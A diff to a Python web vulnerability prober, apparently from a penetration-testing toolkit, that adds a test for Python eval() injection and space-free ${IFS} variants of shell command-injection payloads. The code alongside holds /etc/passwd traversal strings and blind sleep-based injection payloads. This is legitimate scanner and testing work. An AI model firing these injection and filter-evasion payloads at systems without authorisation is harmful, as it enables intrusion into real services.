@@ -31,7 +31,7 @@ PARAM_RE = re.compile(r"[\w.\[\]-]{1,60}")
 # Fichiers statiques : leurs « ?v=3 » ne mènent à rien
 STATIC_EXT = (".js", ".mjs", ".css", ".png", ".jpg", ".jpeg", ".gif", ".svg", ".ico", ".woff", ".woff2", ".map")
 URL_SOURCES = ("urls", "arjun", "ffuf", "gobuster", "feroxbuster", "nikto", "manuel", "js")
-TESTS = ("lfi", "ssti", "cmd")
+TESTS = ("lfi", "ssti", "cmd", "pyeval")
 
 LFI = [
     ("../../../../../../../../etc/passwd", r"root:[^:\n]*:0:0:"),
@@ -170,9 +170,11 @@ class Prober:
     def cmd(self, t: Target, baseline: str) -> dict | None:
         a, b = 1000 + secrets.randbelow(9000), 1000 + secrets.randbelow(9000)
         o, product = t.original, a * b
-        echo = f"echo chc$(({a}*{b}))"
+        echo, echo_ifs = f"echo chc$(({a}*{b}))", f"echo${{IFS}}chc$(({a}*{b}))"
         for payload, proof in ((f"{o};{echo}", f"chc{product}"), (f"{o}|{echo}", f"chc{product}"),
                                (f"{o}\n{echo}", f"chc{product}"), (f"{o}$({echo})", f"chc{product}"),
+                               # variantes sans espace (filtre qui bloque juste " ") : ${IFS} les remplace
+                               (f"{o};{echo_ifs}", f"chc{product}"), (f"{o}|{echo_ifs}", f"chc{product}"),
                                (f"{o}&set /a {a}*{b}", str(product))):       # Windows
             r = self.fetch(t, payload)
             if proof in r["text"] and proof not in baseline:
@@ -181,11 +183,24 @@ class Prober:
             return None
         usual = self.fetch(t, o)["time"]
         for payload in (f"{o};sleep {SLEEP}", f"{o}|sleep {SLEEP}", f"{o}$(sleep {SLEEP})",
-                        f"{o}&ping -n {SLEEP + 1} 127.0.0.1"):
+                        f"{o};sleep${{IFS}}{SLEEP}", f"{o}&ping -n {SLEEP + 1} 127.0.0.1"):
             r = self.fetch(t, payload)
             # Deux fois de suite : une page lente par hasard ne suffit pas
             if r["time"] >= usual + SLEEP - 1 and self.fetch(t, payload)["time"] >= usual + SLEEP - 1:
                 return self.hit(t, "cmd", payload, r, f"réponse retardée de {r['time'] - usual:.0f} s (aveugle)")
+        return None
+
+    def pyeval(self, t: Target, baseline: str) -> dict | None:
+        """Le paramètre va directement dans un eval()/exec() Python (pas de moteur de template,
+        pas de commande système) : un calcul sans aucun délimiteur suffit (ex. Searchor, Busqueda).
+        Pas de valeur réutilisée telle quelle dans le payload : un simple reflet ne doit pas suffire."""
+        a, b = 1000 + secrets.randbelow(9000), 1000 + secrets.randbelow(9000)
+        product = a * b
+        payload = f"{a}*{b}"
+        r = self.fetch(t, payload)
+        for shown in (str(product), f"{product:,}"):
+            if shown in r["text"] and shown not in baseline and payload not in r["text"]:
+                return self.hit(t, "pyeval", payload, r, f"{a}*{b} = {shown}")
         return None
 
     def run(self, t: Target, tests=TESTS) -> list[dict]:
